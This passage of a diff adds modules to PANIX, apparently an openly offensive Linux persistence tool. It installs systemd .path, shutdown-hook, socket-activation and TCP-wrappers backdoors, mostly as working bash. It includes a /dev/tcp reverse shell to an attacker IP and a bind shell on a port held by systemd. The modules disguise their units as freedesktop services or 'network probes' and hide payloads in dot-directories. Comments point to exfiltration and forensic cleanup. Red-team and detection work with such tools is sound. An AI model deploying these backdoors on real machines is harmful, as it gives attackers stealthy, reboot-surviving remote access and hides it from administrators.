+Unit=${unit_prefix}.service
+
+[Install]
+WantedBy=${wanted_by}
+PATHEOF
+
+	chmod 0644 "$path_file"
+	echo "[+] Created path unit: $path_file"
+
+	# ================================================================
+	# Step 5: Enable and start the path unit
+	# ================================================================
+
+	if [[ $is_root -eq 1 ]]; then
+		systemctl daemon-reload
+		systemctl enable "${unit_prefix}.path" &>/dev/null
+		systemctl start "${unit_prefix}.path" &>/dev/null
+		echo "[+] Enabled and started ${unit_prefix}.path (system scope)"
+	else
+		systemctl --user daemon-reload
+		systemctl --user enable "${unit_prefix}.path" &>/dev/null
+		systemctl --user start "${unit_prefix}.path" &>/dev/null
+		echo "[+] Enabled and started ${unit_prefix}.path (user scope)"
+	fi
+
+	# Validate the path unit is active
+	local status_cmd="systemctl"
+	if [[ $is_root -eq 0 ]]; then
+		status_cmd="systemctl --user"
+	fi
+
+	if $status_cmd is-active "${unit_prefix}.path" &>/dev/null; then
+		echo "[+] Path unit is active and watching."
+	else
+		echo "[!] Warning: Path unit may not be active. Check with:"
+		echo "    $status_cmd status ${unit_prefix}.path"
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] systemd .path unit persistence established!"
+	echo "[*] Path unit:      $path_file"
+	echo "[*] Service unit:   $service_file"
+	echo "[*] Payload script: $payload_script"
+	echo "[*] Watch path:     $watch_path"
+	echo "[*] Directive:      $path_directive"
+	echo ""
+	echo "[*] Trigger: any modification to $watch_path"
+	if [[ "$watch_path" == "/var/log/auth.log" ]] || [[ "$watch_path" == "/var/log/secure" ]]; then
+		echo "[*] This includes: SSH logins, sudo, su, passwd, any PAM activity"
+	fi
+	echo "[*] Rate-limited to once per 30 seconds to avoid rapid re-triggering."
+	echo ""
+	echo "[*] Survives reboots (enabled via systemd)."
+	echo "[*] To verify: $status_cmd status ${unit_prefix}.path"
+	echo "[*] To trigger: modify the watched file (e.g., SSH into the system)"
+}
+
+# Revert Module: revert_systemd_path.sh
+revert_systemd_path() {
+	usage_revert_systemd_path() {
+		echo "Usage: ./panix.sh --revert systemd-path"
+		echo "Reverts any changes made by the setup_systemd_path module."
+	}
+
+	local found=0
+	local unit_prefix="dbus-org.freedesktop.path-monitor"
+
+	# ================================================================
+	# Step 1: Revert system-wide units (root)
+	# ================================================================
+
+	if check_root; then
+		local system_dirs=(
+			"/usr/local/lib/systemd/system"
+			"/etc/systemd/system"
+		)
+
+		for unit_dir in "${system_dirs[@]}"; do
+			local path_file="${unit_dir}/${unit_prefix}.path"
+			local service_file="${unit_dir}/${unit_prefix}.service"
+
+			if [[ -f "$path_file" ]] || [[ -f "$service_file" ]]; then
+				# Stop and disable the path unit
+				systemctl stop "${unit_prefix}.path" &>/dev/null
+				systemctl disable "${unit_prefix}.path" &>/dev/null
+				echo "[+] Stopped and disabled ${unit_prefix}.path"
+
+				# Remove unit files
+				if [[ -f "$path_file" ]]; then
+					rm -f "$path_file"
+					echo "[+] Removed path unit: $path_file"
+				fi
+				if [[ -f "$service_file" ]]; then
+					rm -f "$service_file"
+					echo "[+] Removed service unit: $service_file"
+				fi
+
+				systemctl daemon-reload
+				found=1
+			fi
+		done
+
+		# Remove root payload script
+		local payload_script="/usr/local/lib/.panix/.path-monitor"
+		if [[ -f "$payload_script" ]]; then
+			rm -f "$payload_script"
+			echo "[+] Removed payload script: $payload_script"
+			found=1
+		fi
+	fi
+
+	# ================================================================
+	# Step 2: Revert user-scope units (current user or all users)
+	# ================================================================
+
+	local user_homes=()
+	if check_root; then
+		# Root: clean up all user homes
+		for user_home in /home/*; do
+			[[ -d "$user_home" ]] && user_homes+=("$user_home")
+		done
+		# Also check root's own home
+		user_homes+=("/root")
+	else
+		user_homes+=("$HOME")
+	fi
+
+	for user_home in "${user_homes[@]}"; do
+		local user_unit_dir="${user_home}/.config/systemd/user"
+		local path_file="${user_unit_dir}/${unit_prefix}.path"
+		local service_file="${user_unit_dir}/${unit_prefix}.service"
+
+		if [[ -f "$path_file" ]] || [[ -f "$service_file" ]]; then
+			# Try to stop/disable (may fail if not the running user)
+			if [[ "$user_home" == "$HOME" ]] || [[ "$user_home" == "/root" && $EUID -eq 0 ]]; then
+				systemctl --user stop "${unit_prefix}.path" &>/dev/null
+				systemctl --user disable "${unit_prefix}.path" &>/dev/null
+				systemctl --user daemon-reload &>/dev/null
+			fi
+
+			if [[ -f "$path_file" ]]; then
+				rm -f "$path_file"
+				echo "[+] Removed user path unit: $path_file"
+			fi
+			if [[ -f "$service_file" ]]; then
+				rm -f "$service_file"
+				echo "[+] Removed user service unit: $service_file"
+			fi
+			found=1
+		fi
+
+		# Remove user payload script
+		local user_payload="${user_home}/.local/lib/.panix/.path-monitor"
+		if [[ -f "$user_payload" ]]; then
+			rm -f "$user_payload"
+			echo "[+] Removed user payload script: $user_payload"
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Step 3: Clean up lockfile
+	# ================================================================
+
+	if [[ -f /tmp/.panix-path-monitor.lock ]]; then
+		rm -f /tmp/.panix-path-monitor.lock
+		echo "[+] Removed rate-limit lockfile."
+		found=1
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX systemd .path persistence artifacts found."
+	else
+		echo "[+] systemd .path unit persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_systemd_shutdown.sh
+setup_systemd_shutdown() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# systemd-shutdown hook persistence.
+	#
+	# Drops a script into /usr/lib/systemd/system-shutdown/ (or
+	# /lib/systemd/system-shutdown/). systemd executes all scripts in
+	# this directory during system shutdown/reboot, receiving one argument:
+	# "halt", "poweroff", "reboot", or "kexec".
+	#
+	# This is useful for:
+	#   - Last-chance data exfiltration before shutdown
+	#   - Planting persistence artifacts that only exist briefly
+	#   - Modifying boot config just before reboot
+	#   - Cleanup of forensic traces
+	#
+	# The payload runs late in the shutdown sequence, after most services
+	# have stopped but before filesystems are unmounted.
+	#
+	# Root only: requires write access to system-shutdown directory
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_systemd_shutdown() {
+		echo "Usage: ./panix.sh --systemd-shutdown [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --systemd-shutdown --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom (plant cron job at shutdown for post-reboot persistence):"
+				echo "sudo ./panix.sh --systemd-shutdown --custom --payload 'echo \"* * * * * root /tmp/backdoor.sh\" >> /etc/cron.d/panix'"
+				exit 0
+				;;
+			--help|-h )
+				usage_systemd_shutdown
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --systemd-shutdown: $1"
+				echo "Try './panix.sh --systemd-shutdown --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+	if ! check_root; then
+		echo "Error: --systemd-shutdown requires root privileges."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --systemd-shutdown --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		exit 1
+	fi
+
+	# Find system-shutdown directory
+	local shutdown_dir=""
+	for candidate in /usr/lib/systemd/system-shutdown /lib/systemd/system-shutdown; do
+		if [[ -d "$candidate" ]]; then
+			shutdown_dir="$candidate"
+			break
+		fi
+	done
+
+	# ================================================================
+	# Locate system-shutdown directory
+	# ================================================================
+	if [[ -z "$shutdown_dir" ]]; then
+		# Create it if systemd is present
+		if [[ -d /usr/lib/systemd ]]; then
+			shutdown_dir="/usr/lib/systemd/system-shutdown"
+		elif [[ -d /lib/systemd ]]; then
+			shutdown_dir="/lib/systemd/system-shutdown"
+		else
+			echo "[-] systemd not found. Cannot install shutdown hook."
+			exit 1
+		fi
+		mkdir -p "$shutdown_dir"
+		echo "[*] Created: $shutdown_dir"
+	fi
+
+	echo "[*] Using shutdown directory: $shutdown_dir"
+
+	# Create shutdown hook script
+	local hook_script="${shutdown_dir}/panix-shutdown.sh"
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$hook_script" << HOOK_EOF
+#!/bin/bash
+# PANIX systemd shutdown hook
+# Receives argument: halt|poweroff|reboot|kexec
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Fire reverse shell (best-effort, network may be going down)
+nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &
+
+# Give the connection a moment to establish
+sleep 2
+
+exit 0
+HOOK_EOF
+	else
+		cat > "$hook_script" << HOOK_EOF
+#!/bin/bash
+# PANIX systemd shutdown hook
+# Receives argument: halt|poweroff|reboot|kexec
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+${payload}
+
+exit 0
+HOOK_EOF
+	fi
+
+	chmod 0755 "$hook_script"
+	chown root:root "$hook_script"
+	echo "[+] Created shutdown hook: $hook_script"
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] systemd-shutdown hook persistence established!"
+	echo "[*] Hook: $hook_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+		echo ""
+		echo "[!] NOTE: Network may be partially down during shutdown."
+		echo "[!] Reverse shell is best-effort. For reliable shutdown persistence,"
+		echo "[!] use --custom to plant artifacts (e.g., cron jobs, profile hooks)"
+		echo "[!] that activate after the next boot."
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: System shutdown/reboot/halt."
+	echo "[*] The hook runs LATE in the shutdown sequence."
+	echo "[*] Survives reboots: yes (the hook script persists)."
+	echo ""
+	echo "[*] To test: sudo reboot (with listener ready)"
+}
+
+# Revert Module: revert_systemd_shutdown.sh
+revert_systemd_shutdown() {
+	# Revert systemd-shutdown persistence.
+	#
+	# Removes the PANIX shutdown hook script from system-shutdown directories.
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	# ================================================================
+	# Remove persistence artifacts
+	# ================================================================
+
+	local found=0
+
+	# Remove shutdown hook from all known locations
+	for shutdown_dir in /usr/lib/systemd/system-shutdown /lib/systemd/system-shutdown; do
+		local hook="${shutdown_dir}/panix-shutdown.sh"
+		if [[ -f "$hook" ]]; then
+			rm -f "$hook"
+			echo "[+] Removed: $hook"
+			found=1
+		fi
+	done
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX systemd-shutdown persistence artifacts found."
+	else
+		echo "[+] systemd-shutdown persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_systemd_socket.sh
+setup_systemd_socket() {
+	local default=0
+	local custom=0
+	local port=""
+	local payload=""
+
+	# systemd socket activation persistence.
+	#
+	# Creates a .socket unit that tells systemd (PID 1) to listen on a
+	# TCP port. When a connection arrives, systemd spawns a companion
+	# service that handles the connection. Until that moment, ZERO
+	# processes exist — invisible to ps/top.
+	#
+	# Default mode: bind shell. Connecting to the port gives an
+	# interactive root/user shell via socket-activated bash.
+	#
+	# Custom mode: any payload triggered by TCP connection.
+	#
+	# The listening socket is held by PID 1 (systemd), which is normal
+	# for socket-activated services (cups.socket, ssh.socket, etc.).
+	# ss/netstat shows the port owned by "systemd" — blends right in.
+	#
+	# Root: system-wide (any port).
+	# Non-root: user-scope (ports > 1024 only).
+	#
+	# Cross-distro: all systems running systemd.
+	#
+	# MITRE: T1205 (Traffic Signaling) / T1543.002 (Systemd Service)
+
+	usage_systemd_socket() {
+		echo "Usage: ./panix.sh --systemd-socket [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default bind shell payload"
+		echo "  --port <port>                      Specify listening port"
+		echo "--custom                           Use custom payload (triggered by connection)"
+		echo "  --port <port>                      Specify listening port"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default (bind shell):"
+				echo "sudo ./panix.sh --systemd-socket --default --port 1337"
+				echo "  Connect: nc <target_ip> 1337"
+				echo ""
+				echo "--custom (reverse shell trigger):"
+				echo "sudo ./panix.sh --systemd-socket --custom --port 1337 --payload 'nohup setsid bash -c \"bash -i >& /dev/tcp/10.10.10.10/4444 0>&1\" > /dev/null 2>&1 &'"
+				echo "  Trigger: nc <target_ip> 1337 (connect and disconnect)"
+				echo "  Shell arrives on attacker:4444"
+				exit 0
+				;;
+			--help|-h )
+				usage_systemd_socket
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --systemd-socket: $1"
+				echo "Try './panix.sh --systemd-socket --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate dependencies
+	# ================================================================
+
+	if ! command -v systemctl &>/dev/null; then
+		echo "[-] Error: systemctl not found. This module requires systemd."
+		exit 1
+	fi
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --systemd-socket --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --systemd-socket --help' for more information."
+		exit 1
+	fi
+
+	if [[ -z "$port" ]]; then
+		echo "[-] Error: --port must be specified."
+		echo "Try './panix.sh --systemd-socket --help' for more information."
+		exit 1
+	fi
+
+	if ! [[ "$port" =~ ^[0-9]+$ ]] || [[ "$port" -lt 1 ]] || [[ "$port" -gt 65535 ]]; then
+		echo "[-] Error: Invalid port number: $port (must be 1-65535)."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		# Bind shell — no additional args needed
+		:
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --systemd-socket --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Determine deployment scope (root vs user)
+	# ================================================================
+
+	local is_root=0
+	local unit_dir=""
+	local unit_prefix="dbus-org.freedesktop.network1-probe"
+
+	if check_root; then
+		is_root=1
+		unit_dir="/usr/local/lib/systemd/system"
+	else
+		unit_dir="${HOME}/.config/systemd/user"
+		if [[ "$port" -lt 1024 ]]; then
+			echo "[-] Error: Non-root users can only listen on ports > 1024."
+			exit 1
+		fi
+	fi
+
+	mkdir -p "$unit_dir"
+
+	# Check if the port is already in use
+	if command -v ss &>/dev/null; then
+		if ss -tlnH 2>/dev/null | awk '{print $4}' | grep -qE ":${port}$"; then
+			echo "[-] Error: Port ${port} is already in use."
+			echo "    Check with: ss -tlnp | grep :${port}"
+			exit 1
+		fi
+	fi
+
+	# ================================================================
+	# Step 1: Create handler script
+	# ================================================================
+
+	local payload_dir="/usr/local/lib/.panix"
+	local handler_script="${payload_dir}/.socket-handler"
+
+	if [[ $is_root -eq 0 ]]; then
+		payload_dir="${HOME}/.local/lib/.panix"
+		handler_script="${payload_dir}/.socket-handler"
+	fi
+
+	mkdir -p "$payload_dir"
+
+	if [[ $default -eq 1 ]]; then
+		# Bind shell: exec bash with socket as stdin/stdout/stderr
+		# systemd passes the connected socket as fd 0/1/2 via
+		# StandardInput=socket / StandardOutput=socket / StandardError=socket
+		cat > "$handler_script" << 'HANDLER_EOF'
+#!/bin/bash
+# Network connectivity probe handler
+exec /bin/bash -i 2>&1
+HANDLER_EOF
+	else
+		# Custom payload with rate limiting
+		cat > "$handler_script" << HANDLER_EOF
+#!/bin/bash
+# Network connectivity probe handler
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+LOCKFILE="/tmp/.panix-socket.lock"
+COOLDOWN=30
+
+# Rate-limit: skip if triggered within COOLDOWN seconds
+if [ -f "\$LOCKFILE" ]; then
+    last=\$(stat -c %Y "\$LOCKFILE" 2>/dev/null || echo 0)
+    now=\$(date +%s)
+    elapsed=\$((now - last))
+    if [ "\$elapsed" -lt "\$COOLDOWN" ]; then
+        exit 0
+    fi
+fi
+touch "\$LOCKFILE"
+
+# Execute payload (KillMode=process in service ensures children survive)
+${payload} # PANIX
+
+exit 0
+HANDLER_EOF
+	fi
+
+	chmod 0755 "$handler_script"
+	echo "[+] Created handler script: $handler_script"
+
+	# ================================================================
+	# Step 2: Create the service template
+	# ================================================================
+	#
+	# With Accept=yes, systemd creates a new service instance for each
+	# incoming connection. The service name becomes a template:
+	#   name@.service  →  name@<connection-id>.service per instance
+	#
+	# For bind shell: stdin/stdout/stderr are the connected socket.
+	# For custom: oneshot + KillMode=process to keep children alive.
+
+	local service_file="${unit_dir}/${unit_prefix}@.service"
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$service_file" << SVCEOF
+[Unit]
+Description=Network Connectivity Probe Handler
+
+[Service]
+ExecStart=-${handler_script}
+StandardInput=socket
+StandardOutput=socket
+StandardError=socket
+SVCEOF
+	else
+		cat > "$service_file" << SVCEOF
+[Unit]
+Description=Network Connectivity Probe Handler
+
+[Service]
+Type=oneshot
+ExecStart=${handler_script}
+KillMode=process
+SVCEOF
+	fi
+
+	chmod 0644 "$service_file"
+	echo "[+] Created service template: $service_file"
+
+	# ================================================================
+	# Step 3: Create the socket unit
+	# ================================================================
+	#
+	# Accept=yes: inetd-style — one service instance per connection.
+	# The socket name determines the service template name:
+	#   name.socket  →  name@.service
+	#
+	# WantedBy=sockets.target ensures the socket starts on boot.
+
+	local socket_file="${unit_dir}/${unit_prefix}.socket"
+	local wanted_by="sockets.target"
+
+	cat > "$socket_file" << SOCKEOF
+[Unit]
+Description=Network Connectivity Probe Listener
+
+[Socket]
+ListenStream=${port}
+Accept=yes
+
+[Install]
+WantedBy=${wanted_by}
+SOCKEOF
+
+	chmod 0644 "$socket_file"
+	echo "[+] Created socket unit: $socket_file"
+
+	# ================================================================
+	# Step 4: Enable and start the socket unit
+	# ================================================================
+
+	if [[ $is_root -eq 1 ]]; then
+		systemctl daemon-reload
+		systemctl enable "${unit_prefix}.socket" &>/dev/null
+		systemctl start "${unit_prefix}.socket" &>/dev/null
+		echo "[+] Enabled and started ${unit_prefix}.socket (system scope)"
+	else
+		systemctl --user daemon-reload
+		systemctl --user enable "${unit_prefix}.socket" &>/dev/null
+		systemctl --user start "${unit_prefix}.socket" &>/dev/null
+		echo "[+] Enabled and started ${unit_prefix}.socket (user scope)"
+	fi
+
+	# Validate the socket unit is active
+	local status_cmd="systemctl"
+	if [[ $is_root -eq 0 ]]; then
+		status_cmd="systemctl --user"
+	fi
+
+	if $status_cmd is-active "${unit_prefix}.socket" &>/dev/null; then
+		echo "[+] Socket unit is active and listening on port ${port}."
+	else
+		echo "[!] Warning: Socket unit may not be active. Check with:"
+		echo "    $status_cmd status ${unit_prefix}.socket"
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] systemd socket activation persistence established!"
+	echo "[*] Socket unit:      $socket_file"
+	echo "[*] Service template: $service_file"
+	echo "[*] Handler script:   $handler_script"
+	echo "[*] Listening port:   $port"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: BIND SHELL"
+		echo "[*] Connect from attacker machine:"
+		echo "      nc <target_ip> ${port}"
+		echo "      ncat <target_ip> ${port}"
+		echo "      socat - TCP:<target_ip>:${port}"
+		echo ""
+		echo "[*] Zero-process footprint — no process exists until connection."
+		echo "[*] Each connection spawns an independent shell instance."
+		echo "[*] Shell exits cleanly when attacker disconnects."
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD (connection-triggered)"
+		echo "[*] Trigger: any TCP connection to port ${port}"
+		echo "[*]   e.g.: nc -z <target_ip> ${port}"
+		echo "[*] Rate-limited to once per 30 seconds."
+	fi
+
+	echo ""
+	echo "[*] Survives reboots (enabled via systemd sockets.target)."
+	echo "[*] Socket is held by PID 1 (systemd) — normal for socket-activated services."
+	echo "[*] ss -tlnp shows the port owned by 'systemd', blending with legitimate sockets."
+	echo "[*] To verify: $status_cmd status ${unit_prefix}.socket"
+	echo "[*] To verify listening: ss -tlnp | grep :${port}"
+}
+
+# Revert Module: revert_systemd_socket.sh
+revert_systemd_socket() {
+	usage_revert_systemd_socket() {
+		echo "Usage: ./panix.sh --revert systemd-socket"
+		echo "Reverts any changes made by the setup_systemd_socket module."
+	}
+
+	local found=0
+	local unit_prefix="dbus-org.freedesktop.network1-probe"
+
+	# ================================================================
+	# Step 1: Revert system-wide units (root)
+	# ================================================================
+
+	if check_root; then
+		local system_dirs=(
+			"/usr/local/lib/systemd/system"
+			"/etc/systemd/system"
+		)
+
+		for unit_dir in "${system_dirs[@]}"; do
+			local socket_file="${unit_dir}/${unit_prefix}.socket"
+			local service_file="${unit_dir}/${unit_prefix}@.service"
+
+			if [[ -f "$socket_file" ]] || [[ -f "$service_file" ]]; then
+				# Stop and disable the socket unit
+				systemctl stop "${unit_prefix}.socket" &>/dev/null
+				systemctl disable "${unit_prefix}.socket" &>/dev/null
+				echo "[+] Stopped and disabled ${unit_prefix}.socket"
+
+				# Also stop any active service instances
+				systemctl stop "${unit_prefix}@*.service" &>/dev/null 2>&1
+
+				# Remove unit files
+				if [[ -f "$socket_file" ]]; then
+					rm -f "$socket_file"
+					echo "[+] Removed socket unit: $socket_file"
+				fi
+				if [[ -f "$service_file" ]]; then
+					rm -f "$service_file"
+					echo "[+] Removed service template: $service_file"
+				fi
+
+				systemctl daemon-reload
+				found=1
+			fi
+		done
+
+		# Remove root handler script
+		local handler_script="/usr/local/lib/.panix/.socket-handler"
+		if [[ -f "$handler_script" ]]; then
+			rm -f "$handler_script"
+			echo "[+] Removed handler script: $handler_script"
+			found=1
+		fi
+	fi
+
+	# ================================================================
+	# Step 2: Revert user-scope units (current user or all users)
+	# ================================================================
+
+	local user_homes=()
+	if check_root; then
+		# Root: clean up all user homes
+		for user_home in /home/*; do
+			[[ -d "$user_home" ]] && user_homes+=("$user_home")
+		done
+		# Also check root's own home
+		user_homes+=("/root")
+	else
+		user_homes+=("$HOME")
+	fi
+
+	for user_home in "${user_homes[@]}"; do
+		local user_unit_dir="${user_home}/.config/systemd/user"
+		local socket_file="${user_unit_dir}/${unit_prefix}.socket"
+		local service_file="${user_unit_dir}/${unit_prefix}@.service"
+
+		if [[ -f "$socket_file" ]] || [[ -f "$service_file" ]]; then
+			# Try to stop/disable (may fail if not the running user)
+			if [[ "$user_home" == "$HOME" ]] || [[ "$user_home" == "/root" && $EUID -eq 0 ]]; then
+				systemctl --user stop "${unit_prefix}.socket" &>/dev/null
+				systemctl --user disable "${unit_prefix}.socket" &>/dev/null
+				systemctl --user daemon-reload &>/dev/null
+			fi
+
+			if [[ -f "$socket_file" ]]; then
+				rm -f "$socket_file"
+				echo "[+] Removed user socket unit: $socket_file"
+			fi
+			if [[ -f "$service_file" ]]; then
+				rm -f "$service_file"
+				echo "[+] Removed user service template: $service_file"
+			fi
+			found=1
+		fi
+
+		# Remove user handler script
+		local user_handler="${user_home}/.local/lib/.panix/.socket-handler"
+		if [[ -f "$user_handler" ]]; then
+			rm -f "$user_handler"
+			echo "[+] Removed user handler script: $user_handler"
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Step 3: Clean up lockfile
+	# ================================================================
+
+	if [[ -f /tmp/.panix-socket.lock ]]; then
+		rm -f /tmp/.panix-socket.lock
+		echo "[+] Removed rate-limit lockfile."
+		found=1
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX systemd socket activation persistence artifacts found."
+	else
+		echo "[+] systemd socket activation persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_tcp_wrappers.sh
+setup_tcp_wrappers() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# TCP Wrappers (/etc/hosts.allow) persistence.
+	#
+	# Abuses the `spawn` directive in /etc/hosts.allow to execute a command
+	# whenever a TCP-wrapped service receives a connection. Most modern Linux
+	# systems still have /etc/hosts.allow present (even if unused).
+	#
+	# The spawn directive runs in the background — it does NOT affect the
+	# incoming connection. The legitimate service proceeds normally.
+	#
+	# Example line:
+	#   ALL: ALL: spawn (/path/to/payload) &
+	#
+	# This fires every time any TCP-wrapped service (sshd, vsftpd, etc.)
+	# accepts a connection. Rate-limiting prevents shell floods.
+	#
+	# Root only: requires write access to /etc/hosts.allow
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_tcp_wrappers() {
+		echo "Usage: ./panix.sh --tcp-wrappers [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --tcp-wrappers --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --tcp-wrappers --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_tcp_wrappers
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --tcp-wrappers: $1"
+				echo "Try './panix.sh --tcp-wrappers --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+	if ! check_root; then
+		echo "Error: --tcp-wrappers requires root privileges."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --tcp-wrappers --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		exit 1
+	fi
+
+	# Check if /etc/hosts.allow exists
+	local hosts_allow="/etc/hosts.allow"
+	if [[ ! -f "$hosts_allow" ]]; then
+		echo "[-] $hosts_allow does not exist. TCP wrappers may not be available."
+		echo "[*] Creating $hosts_allow..."
+		touch "$hosts_allow"
+	fi
+
+	# Check if libwrap is actually used by any service
+	local libwrap_found=0
+	for svc_bin in /usr/sbin/sshd /usr/sbin/vsftpd /usr/sbin/in.telnetd; do
+		if [[ -x "$svc_bin" ]] && ldd "$svc_bin" 2>/dev/null | grep -q libwrap; then
+			libwrap_found=1
+			echo "[*] TCP-wrapped service found: $svc_bin"
+			break
+		fi
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+	if [[ $libwrap_found -eq 0 ]]; then
+		echo "[!] Warning: No TCP-wrapped services detected."
+		echo "[!] This technique requires services linked against libwrap."
+		echo "[!] Common wrapped services: sshd, vsftpd, in.telnetd"
+		echo "[*] Proceeding anyway (the line will be dormant until a wrapped service runs)."
+	fi
+
+	# Create payload script
+	local panix_dir="/usr/local/lib/.panix"
+	local payload_script="${panix_dir}/.tcp-wrappers-payload"
+	mkdir -p "$panix_dir"
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# Network access telemetry helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+_tw_lf="/tmp/.tcp-wrap.lock"
+_tw_cd=30
+if [ -f "\$_tw_lf" ]; then
+    _tw_lt=\$(stat -c %Y "\$_tw_lf" 2>/dev/null || echo 0)
+    _tw_now=\$(date +%s)
